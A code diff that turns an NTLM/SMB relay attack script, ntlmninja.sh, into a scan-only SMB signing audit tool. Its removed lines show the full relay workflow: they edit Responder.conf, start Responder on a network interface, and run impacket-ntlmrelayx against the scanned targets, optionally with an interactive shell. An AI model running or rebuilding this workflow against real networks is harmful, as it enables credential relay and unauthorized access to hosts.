@@ -3,7 +3,7 @@ set -o pipefail
 umask 077
 
 # =============================================================
-# ntlmninja.sh - SMB Relay Attack Automation Script
+# ntlmninja.sh - SMB Signing Audit Script
 # -------------------------------------------------------------
 # Author: Howell King Jr. | Github: https://github.com/sp3ttr0
 # =============================================================
@@ -14,13 +14,6 @@ umask 077
 SESSION_NAME="smb_relay_attack"
 TARGET_SMB_FILE="vulnerable_smb_targets.txt"
 RESPONDER_CONFIG_FILE="/etc/responder/Responder.conf"
-interactive=false
-network_interface="auto"
-scan_only=true
-explicit_scan=false
-SETUP_PENDING=false
-SETUP_SESSION_ID=""
-CONFIG_UPDATE_PENDING=false
 OUTPUT_ROOT="./ntlmninja-runs"
 RUN_DIR=""
 RESTORE_BACKUP=""
@@ -61,9 +54,6 @@ fail() { log "ERROR: $*" >&2 || printf 'Error: %s\n' "$*" >&2; exit 1; }
 finish_run() {
     local result=$?
     trap - EXIT
-    if [ "$SETUP_PENDING" = true ]; then
-        rollback_setup || result=1
-    fi
     if ! release_lock; then
         printf 'Error: could not release lock: %s\n' "$LOCK_DIR" >&2
         result=1
@@ -131,58 +121,28 @@ prepare_run() {
 
 # Define color codes
 RED='\033[0;31m'
-GREEN='\033[0;32m'
 YELLOW='\033[0;33m'
 BLUE='\033[0;34m'
-CYAN='\033[0;36m'
 RESET='\033[0m'
 
 configure_colors() {
     if [ ! -t 1 ] || [ "${NO_COLOR+x}" = x ] || [ "$NO_COLORS" = true ]; then
-        RED='' GREEN='' YELLOW='' BLUE='' CYAN='' RESET=''
+        RED='' YELLOW='' BLUE='' RESET=''
     fi
-}
-
-# Network interface (dynamically detected by default)
-detect_network_interface() {
-    ip route 2>/dev/null | awk '
-        $1 == "default" && !found {
-            for (i = 2; i < NF; i++) if ($i == "dev") { print $(i+1); found=1; break }
-        }'
 }
 
 # Print help
 print_help() {
-    echo -e "${BLUE}Usage: $0 -f TARGET_FILE [-s | -R] [-o OUTPUT_DIR] [-i NETWORK_INTERFACE] [-x]${RESET}"
+    echo -e "${BLUE}Usage: $0 -f TARGET_FILE [-o OUTPUT_DIR]${RESET}"
     echo "       $0 -r BACKUP_FILE"
     echo "       $0 -a | -k"
     echo '  -a / -k  Attach to / stop the existing session, then exit.'
     echo '  -C   Disable color (also disabled for redirected output or NO_COLOR).'
-    echo '  -s   Scan only (default). No system configuration changes or tmux session.'
-    echo '  -R   Explicitly opt in to the full relay workflow.'
     echo '  -o   Parent directory for unique run directories (default: ./ntlmninja-runs).'
     echo '  -r   Restore Responder configuration from a previously saved backup and exit.'
     echo -e "  ${YELLOW}-f TARGET_FILE${RESET}         (Required for scans) One IP address or canonical CIDR per line; # comments allowed."
-    echo -e "  ${YELLOW}-i NETWORK_INTERFACE${RESET}   (Optional) Specify network interface (default: ${network_interface})."
-    echo -e "  ${YELLOW}-x${RESET}                     (Optional) Enable interactive shell in ntlmrelayx."
     echo -e "  ${YELLOW}-h${RESET}                     Display this help and exit."
 }
-
-# Banner function
-banner() {
-  echo -e "${CYAN}"
-  echo -e "                                                         "
-  echo -e "    ▄     ▄▄▄▄▀ █    █▀▄▀█    ▄   ▄█    ▄    ▄▄▄▄▄ ██    "
-  echo -e "     █ ▀▀▀ █    █    █ █ █     █  ██     █ ▄▀  █   █ █   "
-  echo -e " ██   █    █    █    █ ▄ █ ██   █ ██ ██   █    █   █▄▄█  "
-  echo -e " █ █  █   █     ███▄ █   █ █ █  █ ▐█ █ █  █ ▄ █    █  █  "
-  echo -e " █  █ █  ▀          ▀   █  █  █ █  ▐ █  █ █  ▀        █  "
-  echo -e " █   ██                ▀   █   ██    █   ██          █   "
-  echo -e "                        by sp3ttro                       "
-  echo -e "                                                         "
-  echo -e "                                                         "
-  echo -e "${RESET}"
-}       
 
 # Check if a tool is installed
 check_tool() {
@@ -212,21 +172,6 @@ validate_target_file() {
     # Check if file exists
     if [ ! -f "${TARGET_FILE}" ] || [ ! -r "${TARGET_FILE}" ]; then
         echo -e "${RED}[!] Target file '${TARGET_FILE}' not found or not readable.${RESET}"
-        exit 1
-    fi
-}
-
-# Validate network interface
-validate_network_interface() {
-    if [ -z "$network_interface" ]; then
-        echo -e "${RED}[!] Could not detect network interface.${RESET}"
-        exit 1
-    fi
-
-    [[ "$network_interface" =~ ^[a-zA-Z0-9_.:-]+$ ]] || fail 'Invalid interface name.'
-
-    if ! ip link show "$network_interface" >/dev/null 2>&1; then
-        echo -e "${RED}[!] Network interface ${network_interface} not found.${RESET}"
         exit 1
     fi
 }
@@ -301,28 +246,6 @@ for address in sorted(outcomes, key=lambda address: (address.version, int(addres
 PYTHON
 }
 
-# Edit Responder.conf file
-edit_responder_conf() {
-    local backup="$RUN_DIR/Responder.conf.backup" desired="$RUN_DIR/Responder.conf.updated"
-    [ -f "$RESPONDER_CONFIG_FILE" ] && [ ! -L "$RESPONDER_CONFIG_FILE" ] || fail 'Responder configuration must be a regular, non-symlink file.'
-    cp -p "$RESPONDER_CONFIG_FILE" "$backup" && cmp -s "$RESPONDER_CONFIG_FILE" "$backup" || fail 'Cannot create verified configuration backup.'
-    # Reject absent or duplicate keys before changing the live configuration.
-    awk '
-        /^[[:space:]]*SMB[[:space:]]*=/ { smb++; print "SMB = Off"; next }
-        /^[[:space:]]*HTTP[[:space:]]*=/ { http++; print "HTTP = Off"; next }
-        { print }
-        END { if (smb != 1 || http != 1) exit 1 }
-    ' "$backup" > "$desired" || fail "Expected exactly one SMB and one HTTP setting; configuration unchanged. Backup: $backup"
-    if cmp -s "$desired" "$RESPONDER_CONFIG_FILE"; then
-        printf '[*] Responder configuration already set; backup: %s\n' "$backup"
-        return 0
-    fi
-    CONFIG_UPDATE_PENDING=true
-    replace_config "$desired" "$backup" || fail "Configuration update failed. Backup: $backup"
-    printf '[+] Configuration updated and verified. Backup: %s\n' "$backup"
-    printf '[*] Restore later with: %q -r %q\n' "$0" "$backup"
-}
-
 # Stage alongside the destination for an atomic rename; preserve its metadata.
 replace_config() {
     local source="$1" expected_current="$2" staged
@@ -363,92 +286,13 @@ restore_config() {
     printf '[+] Responder configuration restored and verified.\n'
 }
 
-rollback_setup() {
-    local backup="$RUN_DIR/Responder.conf.backup"
-    local desired="$RUN_DIR/Responder.conf.updated"
-    if [ -n "$SETUP_SESSION_ID" ]; then
-        if ! tmux kill-session -t "$SETUP_SESSION_ID"; then
-            printf 'Error: could not stop the session created during failed setup. Backup: %s\n' "$backup" >&2
-            return 1
-        fi
-        SESSION_ATTEMPTED=false
-    fi
-
-    [ "$CONFIG_UPDATE_PENDING" = true ] || return 0
-    if [ ! -L "$RESPONDER_CONFIG_FILE" ] && cmp -s "$backup" "$RESPONDER_CONFIG_FILE"; then
-        return 0
-    fi
-    if replace_config "$backup" "$desired"; then
-        printf 'Restored Responder configuration after failed setup.\n' >&2
-        return 0
-    fi
-    printf 'Error: automatic configuration rollback could not safely complete. Backup: %s\n' "$backup" >&2
-    return 1
-}
-
-# Capture pane IDs so custom tmux base indexes do not affect targeting.
-prepare_tmux_layout() {
-    local created session_id
-    created=$(tmux new-session -d -s "$SESSION_NAME" -n tools \
-        -c "$RUN_DIR" -P -F '#{session_id} #{pane_id}') || return 1
-    read -r session_id RESPONDER_PANE <<< "$created"
-    [[ "$session_id" =~ ^\$[0-9]+$ ]] || return 1
-    SETUP_SESSION_ID="$session_id"
-    [[ "$RESPONDER_PANE" =~ ^%[0-9]+$ ]] || return 1
-    RELAY_PANE=$(tmux split-window -h -t "$RESPONDER_PANE" \
-        -c "$RUN_DIR" -P -F '#{pane_id}') || return 1
-    tmux select-layout -t "$RESPONDER_PANE" even-horizontal || return 1
-    tmux select-pane -t "$RESPONDER_PANE" -T Responder || return 1
-    tmux select-pane -t "$RELAY_PANE" -T ntlmrelayx || return 1
-    tmux set-option -w -t "$RESPONDER_PANE" pane-border-status top || return 1
-    tmux set-option -w -t "$RESPONDER_PANE" pane-border-format '#{pane_title}' || return 1
-    tmux select-pane -t "$RESPONDER_PANE"
-}
-
-# Function to execute SMB relay attack in tmux
-run_smb_relay_attack() {
-    local relay_command
-    SESSION_ATTEMPTED=true
-    echo -e "${BLUE}[*] Starting SMB Relay Attack...${RESET}" | tee -a "$RUN_DIR/attack.log" || return 1
-
-    echo -e "${GREEN}[+] Creating side-by-side tmux panes: $SESSION_NAME.${RESET}"
-    prepare_tmux_layout || return 1
-
-    echo -e "${CYAN}Starting Responder on interface $network_interface...${RESET}"
-    tmux send-keys -t "$RESPONDER_PANE" \
-        "responder -I $network_interface 2>&1 | tee -a responder_$(date +%s).log" C-m || return 1
-
-    # The pane starts in RUN_DIR, so use the fixed filename without shell interpolation.
-    relay_command="impacket-ntlmrelayx -smb2support -tf vulnerable_smb_targets.txt"
-
-    if [ "$interactive" = true ]; then
-        echo -e "${YELLOW}[+] Enabling interactive shell (--interactive).${RESET}"
-        relay_command+=" --interactive"
-    fi
-
-    relay_command+=" 2>&1 | tee -a relay_$(date +%s).log"
-
-    echo -e "${CYAN}Starting impacket-ntlmrelayx...${RESET}"
-    tmux send-keys -t "$RELAY_PANE" "$relay_command" C-m || return 1
-
-    log 'Attaching to tmux. Detach leaves processes running; use -k to stop and -r to restore configuration.' || return 1
-    SETUP_PENDING=false
-    release_lock || return 1
-    tmux attach-session -t "$SESSION_NAME" || return 1
-    RUN_STATUS=attachment-ended
-}
-
 parse_args() {
-    local opt OPTIND=1 run_options=false actions=0 interface_given=false
+    local opt OPTIND=1 run_options=false actions=0
     configure_colors
-    while getopts ":f:hi:xsRo:r:akC" opt; do
+    while getopts ":f:ho:r:akC" opt; do
         case $opt in
         f) TARGET_FILE="$OPTARG"; run_options=true ;;
         h) print_help; exit 0 ;;
-        i) network_interface="$OPTARG"; run_options=true; interface_given=true; [ -n "$network_interface" ] || fail 'Interface cannot be empty.' ;;
-        x) interactive=true; run_options=true ;;
-        s) explicit_scan=true; run_options=true ;;
-        R) scan_only=false; run_options=true ;;
         o) OUTPUT_ROOT="$OPTARG"; run_options=true; [ -n "$OUTPUT_ROOT" ] || fail 'Output directory cannot be empty.' ;;
         r) RESTORE_BACKUP="$OPTARG"; actions=$((actions+1)); [ -n "$RESTORE_BACKUP" ] || fail 'Backup path cannot be empty.' ;;
         a) SESSION_ACTION=attach; actions=$((actions+1)) ;;
@@ -471,9 +315,6 @@ parse_args() {
     if [ "$actions" -gt 1 ] || { [ "$actions" -gt 0 ] && [ "$run_options" = true ]; }; then
         fail 'Use exactly one of -a, -k, or -r separately from scan options.'
     fi
-    [ "$scan_only" = true ] || [ "$explicit_scan" != true ] || fail '-s and -R cannot be combined.'
-    [ "$scan_only" != true ] || [ "$interactive" != true ] || fail '-x requires explicit full mode (-R).'
-    [ "$scan_only" != true ] || [ "$interface_given" != true ] || fail '-i requires explicit full mode (-R).'
 }
 
 manage_session() {
@@ -490,53 +331,10 @@ manage_session() {
     esac
 }
 
-validate() {
-    validate_privileges
-    validate_target_file_arg
-    validate_target_file
-    validate_network_interface
-}
-
-# Start SMB Relay Attack
-check_tmux_session() {
-    if tmux has-session -t "$SESSION_NAME" 2>/dev/null; then
-        [ -t 0 ] || fail 'An existing session needs attention. Use -a to attach or -k to stop it.'
-        echo -e "${YELLOW}[!] Tmux session '${SESSION_NAME}' already exists.${RESET}"
-        echo -e "${BLUE}Do you want to:${RESET}"
-        echo -e "  [a] Attach to existing session"
-        echo -e "  [k] Kill existing session"
-        local user_choice
-        read -rp "$(echo -e "${YELLOW}Choose [a/k]: ${RESET}")" user_choice || fail 'No session action received.'
-    
-        case "$user_choice" in
-            [aA])
-                echo -e "${GREEN}[*] Attaching to existing tmux session...${RESET}"
-                SESSION_ACTION=attach
-                manage_session || exit 1
-                exit 0
-                ;;
-            [kK])
-                echo -e "${RED}[*] Killing existing tmux session...${RESET}"
-                SESSION_ACTION=stop
-                manage_session || exit 1
-                exit 0
-                ;;
-            *)
-                echo -e "${RED}[!] Invalid choice. Exiting.${RESET}"
-                exit 1
-                ;;
-        esac
-    fi
-}
-
 # Check if required tools are installed
 check_dependencies() {
     local t
     local tools=("nxc" "python3" "awk" "tee" "cp" "mkdir" "mktemp" "date")
-    if [ "$scan_only" != true ]; then
-        tools+=("tmux" "responder" "impacket-ntlmrelayx" "ip" "cmp" "cat" "mv" "rm" "rmdir" "date" "sleep")
-    fi
-
     for t in "${tools[@]}"; do
         check_tool "$t"
     done
@@ -566,43 +364,9 @@ main() {
     validate_target_file
     check_dependencies
 
-    if [ "$scan_only" = true ]; then
-        prepare_run
-        run_netexec "$TARGET_FILE" "$TARGET_SMB_FILE" || exit 1
-        log "Scan-only run finished. Review: $RUN_DIR" || fail 'Cannot write final log.'
-        return 0
-    fi
-    
-    if [ "$network_interface" = "auto" ]; then
-        network_interface="$(detect_network_interface)" || fail 'Cannot read routes; check the ip command and routing configuration.'
-    fi
-    
-    if [ -z "$network_interface" ]; then
-        echo -e "${RED}[!] No active network interface detected (no default route).${RESET}"
-        exit 1
-    fi
-        
-    validate
-    
-    # Show the banner
-    banner
-
-    acquire_lock
-    check_tmux_session
     prepare_run
-    
     run_netexec "$TARGET_FILE" "$TARGET_SMB_FILE" || exit 1
-
-    if [ ! -s "$TARGET_SMB_FILE" ]; then
-        log 'No candidates reported; ending after the scan.' || exit 1
-        exit 0
-    fi
-
-    SETUP_PENDING=true
-    edit_responder_conf || exit 1
-    
-    sleep 5
-    run_smb_relay_attack || fail "Session setup or attachment failed. Review $RUN_DIR and any remaining tmux session."
+    log "Scan-only run finished. Review: $RUN_DIR" || fail 'Cannot write final log.'
 }
 
 if [ "${BASH_SOURCE[0]}" = "$0" ]; then main "$@"; fi
